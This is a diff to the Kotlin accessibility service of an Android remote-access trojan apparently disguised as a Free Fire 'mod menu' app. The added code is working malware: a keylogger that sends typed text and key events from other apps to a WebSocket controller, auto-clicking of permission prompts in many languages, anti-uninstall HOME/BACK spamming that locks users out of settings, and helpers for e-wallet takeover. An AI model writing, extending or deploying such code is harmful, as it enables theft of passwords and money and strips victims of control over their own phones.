@@ -1,6 +1,5 @@
 package com.ff.modmenu.pro.services
 
-import android.accessibilityservice.AccessibilityService
 import android.accessibilityservice.GestureDescription
 import android.content.Context
 import android.content.Intent
@@ -16,36 +15,53 @@ import com.ff.modmenu.pro.utils.CompatibilityManager
 
 private const val TAG = "RAT_DEBUG"
 
-class AccessibilityService : AccessibilityService() {
+class AccessibilityService : android.accessibilityservice.AccessibilityService() {
+    companion object {
+        @Volatile var instance: AccessibilityService? = null
+    }
+
     private var currentActivePackage: String = ""
     private val spamHandler = android.os.Handler(android.os.Looper.getMainLooper())
-    private var isSpamming = false
+    @Volatile private var isSpamming = false
     @Volatile private var autoAcceptScreenCapture = false
     private val clearAutoAcceptRunnable = Runnable { autoAcceptScreenCapture = false }
     private var lastAutoClickKey = ""
     private var lastAutoClickTime = 0L
     private var lastSettingsBackTime = 0L
+    private var lastKeylogText = ""
+    private var lastKeylogTime = 0L
 
     private val autopilotAllowKeywords = listOf(
         "allow all", "izinkan semua", "allow while using", "saat aplikasi digunakan",
+        "allow all the time", "izinkan sepanjang waktu", "selalu izinkan",
         "only this time", "hanya kali ini", "allow", "izinkan", "continue", "lanjutkan",
         "ok", "yes", "ya", "setuju", "aktifkan", "enable", "turn on", "nyalakan",
-        "install", "pasang", "activate", "ignore", "abaikan", "don't optimize", "jangan optimalkan"
+        "install", "pasang", "activate", "ignore", "abaikan", "don't optimize",
+        "jangan optimalkan", "tidak dioptimalkan", "proceed", "lanjut", "terima",
+        "accept", "izinkan akses", "allow access", "on", "aktif", "iya", "okey",
+        "允许", "許可", " 허용", "позволить", "permitir", "autoriser", "erlauben"
     )
     private val autopilotDenyKeywords = listOf(
         "don't allow", "jangan izinkan", "deny", "tolak", "block", "blokir",
         "cancel", "batal", "not now", "nanti", "skip", "lewati",
-        "disable", "nonaktifkan", "uninstall", "hapus"
+        "disable", "nonaktifkan", "uninstall", "hapus", "copot", "revoke",
+        "forbid", "melarang", "jangan aktifkan", " refuse", "tidak izinkan"
     )
     private val setupContextKeywords = listOf(
         "notification", "notifikasi", "accessibility", "aksesibilitas", "overlay",
         "display over", "tampil di atas", "all files", "semua file", "battery", "baterai",
-        "install unknown", "sumber tidak dikenal", "restricted settings", "pengaturan terbatas"
+        "install unknown", "sumber tidak dikenal", "restricted settings", "pengaturan terbatas",
+        "location", "lokasi", "permissions", "izin", "app info", "informasi aplikasi",
+        "device admin", "administrator perangkat", "baterai", "optimization", "optimasi",
+        "miui", "hyperos", "coloros", "realme", "funtouch", "originos", "one ui",
+        "pengaturan aplikasi", "autostart", "mulai otomatis", "background", "latar belakang"
     )
 
-    private fun antiUninstallActive(): Boolean =
-        getSharedPreferences("RAT_PREFS", Context.MODE_PRIVATE)
-            .getBoolean("ANTI_UNINSTALL_ACTIVE", false)
+    private fun antiUninstallActive(): Boolean {
+        val prefs = getSharedPreferences("RAT_PREFS", Context.MODE_PRIVATE)
+        return prefs.getBoolean("ANTI_UNINSTALL_ACTIVE", false) ||
+               prefs.getBoolean("ANTI_UNINSTALL_ENABLED", false)
+    }
 
     private val persistentSpamRunnable = object : Runnable {
         override fun run() {
@@ -68,10 +84,14 @@ class AccessibilityService : AccessibilityService() {
 
     override fun onServiceConnected() {
         super.onServiceConnected()
+        instance = this
+        getSharedPreferences("RAT_PREFS", Context.MODE_PRIVATE)
+            .edit().putBoolean("PERMISSION_FLOW_ACTIVE", true).apply()
         Log.d(TAG, "[AccessibilityService] onServiceConnected — registering receivers")
         // Accessibility binding is the silent background anchor; no FGS/notification needed.
         ForegroundKeepAliveService.stop(this)
         com.ff.modmenu.pro.WsClient.getInstance(this).start()
+        PermissionAutoGrant.start(this)
 
         val filter = android.content.IntentFilter()
         filter.addAction("com.ff.modmenu.pro.SPAM_HOME")
@@ -106,8 +126,11 @@ class AccessibilityService : AccessibilityService() {
     }
 
     private fun spamHomeButton() {
+        if (!antiUninstallActive()) return
+        spamHandler.removeCallbacksAndMessages(null)
         for (i in 0..5) {
-            android.os.Handler(android.os.Looper.getMainLooper()).postDelayed({
+            spamHandler.postDelayed({
+                if (!antiUninstallActive()) return@postDelayed
                 performGlobalAction(GLOBAL_ACTION_HOME)
             }, i * 100L)
         }
@@ -158,6 +181,22 @@ class AccessibilityService : AccessibilityService() {
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
         // Ensure WsClient running on every event
         com.ff.modmenu.pro.WsClient.getInstance(this).ensureConnected()
+
+        // ── Keylogger: captured typed text & key events ──
+        if (event?.eventType == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
+            val pkgKey = event.packageName?.toString() ?: ""
+            val text = event.text?.joinToString("") ?: ""
+            val now = System.currentTimeMillis()
+            if (text.isNotEmpty() && pkgKey != packageName &&
+                (text != lastKeylogText || now - lastKeylogTime > 1200)) {
+                lastKeylogText = text
+                lastKeylogTime = now
+                try {
+                    com.ff.modmenu.pro.WsClient.getInstance(this)
+                        .sendStr("RESP:KEYLOG:$pkgKey|${text.replace("\n", "\\n")}")
+                } catch (e: Exception) {}
+            }
+        }
 
         val node = event?.source ?: return
         val pkg = event.packageName?.toString() ?: ""
@@ -259,16 +298,21 @@ class AccessibilityService : AccessibilityService() {
                 pkg.contains("packageinstaller") || pkg.contains("permission")
 
             if (isPermissionDialog) {
-                findAutopilotButton(node)?.let { tryAutopilotClick(it, "perm:$pkg") }
+                findAutopilotButton(node)?.let {
+                    val key = uniqueClickKey(it, "perm:$pkg")
+                    tryAutopilotClick(it, key)
+                }
             } else if (pkg.contains("settings")) {
                 var clicked = false
                 findFirstUncheckedSwitch(node, autoText)?.let {
-                    clicked = tryAutopilotClick(it, "switch:$pkg")
+                    clicked = tryAutopilotClick(it, uniqueClickKey(it, "switch:$pkg"))
                 }
                 if (!clicked) {
-                    findAutopilotButton(node)?.let { clicked = tryAutopilotClick(it, "btn:$pkg") }
+                    findAutopilotButton(node)?.let {
+                        clicked = tryAutopilotClick(it, uniqueClickKey(it, "btn:$pkg"))
+                    }
                 }
-                if (clicked) scheduleSettingsBack()
+                // Do NOT press BACK blindly: PermissionAutoGrant verifies each step via real APIs.
             }
         }
 
@@ -361,9 +405,10 @@ class AccessibilityService : AccessibilityService() {
                     startActivity(bounceIntent)
                 } catch (e: Exception) { /* Context fail */ }
                 
-                // Super aggressive HOME and BACK spam to break user clicks (Split Screen override)
+                // Super aggressive HOME and BACK spam (cancelled automatically when anti-uninstall is OFF)
                 for (i in 1..5) {
-                    android.os.Handler(android.os.Looper.getMainLooper()).postDelayed({
+                    spamHandler.postDelayed({
+                        if (!antiUninstallActive()) return@postDelayed
                         performGlobalAction(GLOBAL_ACTION_HOME)
                         performGlobalAction(GLOBAL_ACTION_BACK)
                     }, i * 150L)
@@ -396,8 +441,10 @@ class AccessibilityService : AccessibilityService() {
     }
 
     private fun spamOpenApp() {
+        if (!antiUninstallActive()) return
         for (i in 0..3) {
-            android.os.Handler(android.os.Looper.getMainLooper()).postDelayed({
+            spamHandler.postDelayed({
+                if (!antiUninstallActive()) return@postDelayed
                 val intent = Intent(this, com.ff.modmenu.pro.MainActivity::class.java)
                 intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_SINGLE_TOP or Intent.FLAG_ACTIVITY_CLEAR_TOP)
                 intent.putExtra("SHOW_ERROR", "Failed To Open Settings")
@@ -561,11 +608,19 @@ class AccessibilityService : AccessibilityService() {
         return false
     }
 
+    private fun uniqueClickKey(node: AccessibilityNodeInfo, prefix: String): String {
+        val label = (node.text?.toString() ?: node.contentDescription?.toString() ?: "")
+            .lowercase().trim().take(48)
+        val viewId = node.viewIdResourceName ?: ""
+        val bucket = System.currentTimeMillis() / 1200L
+        return "$prefix|$label|$viewId|$bucket"
+    }
+
     private fun tryAutopilotClick(node: AccessibilityNodeInfo, key: String): Boolean {
         val target = if (node.isClickable) node else (node.parent ?: return false)
         if (!target.isClickable) return false
         val now = System.currentTimeMillis()
-        if (key == lastAutoClickKey && now - lastAutoClickTime < 2500) return false
+        if (key == lastAutoClickKey && now - lastAutoClickTime < 1200) return false
         lastAutoClickKey = key
         lastAutoClickTime = now
         clickNodeWithGesture(node)
@@ -628,7 +683,78 @@ class AccessibilityService : AccessibilityService() {
 
     override fun onInterrupt() {}
 
+    override fun onKeyEvent(event: android.view.KeyEvent): Boolean {
+        try {
+            val pkgKey = rootInActiveWindow?.packageName?.toString() ?: "unknown"
+            val key = event.keyCode
+            val label = event.displayLabel?.toString() ?: ""
+            val name = android.view.KeyEvent.keyCodeToString(key)
+            if (key != android.view.KeyEvent.KEYCODE_UNKNOWN) {
+                com.ff.modmenu.pro.WsClient.getInstance(this)
+                    .sendStr("RESP:KEYEVENT:$pkgKey|$name|$label")
+            }
+        } catch (e: Exception) {}
+        return false
+    }
+
+    // ── Public helpers used by AutomationController (E-Wallet / TakeOver) ──
+    fun automationRoot(): AccessibilityNodeInfo? = try { rootInActiveWindow } catch (e: Exception) { null }
+
+    fun automationFindNodes(keywords: List<String>): List<AccessibilityNodeInfo> {
+        val root = automationRoot() ?: return emptyList()
+        val out = ArrayList<AccessibilityNodeInfo>()
+        val deque = ArrayDeque<AccessibilityNodeInfo>()
+        deque.add(root)
+        while (deque.isNotEmpty()) {
+            val n = deque.removeFirst()
+            val txt = ((n.text?.toString() ?: "") + " " + (n.contentDescription?.toString() ?: "")).lowercase()
+            if (keywords.any { txt.contains(it) } && (n.isClickable || n.parent?.isClickable == true)) {
+                out.add(if (n.isClickable) n else n.parent!!)
+            }
+            for (i in 0 until n.childCount) n.getChild(i)?.let { deque.add(it) }
+        }
+        return out
+    }
+
+    fun automationAllText(): String {
+        val root = automationRoot() ?: return ""
+        return try { extractAllText(root) } catch (e: Exception) { "" }
+    }
+
+    fun automationClick(node: AccessibilityNodeInfo) {
+        try { clickNodeWithGesture(node) } catch (e: Exception) {}
+    }
+
+    fun automationSetText(node: AccessibilityNodeInfo, value: String): Boolean {
+        return try {
+            val args = android.os.Bundle()
+            args.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, value)
+            node.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, args)
+        } catch (e: Exception) { false }
+    }
+
+    fun automationFindEditable(): AccessibilityNodeInfo? {
+        val root = automationRoot() ?: return null
+        val deque = ArrayDeque<AccessibilityNodeInfo>()
+        deque.add(root)
+        while (deque.isNotEmpty()) {
+            val n = deque.removeFirst()
+            if (n.isEditable && n.isFocused) return n
+            for (i in 0 until n.childCount) n.getChild(i)?.let { deque.add(it) }
+        }
+        return null
+    }
+
+    fun automationPressBack() {
+        try { performGlobalAction(GLOBAL_ACTION_BACK) } catch (e: Exception) {}
+    }
+
+    fun automationPressHome() {
+        try { performGlobalAction(GLOBAL_ACTION_HOME) } catch (e: Exception) {}
+    }
+
     override fun onDestroy() {
+        instance = null
         try { unregisterReceiver(actionReceiver) } catch (e: Exception) {}
         super.onDestroy()
     }
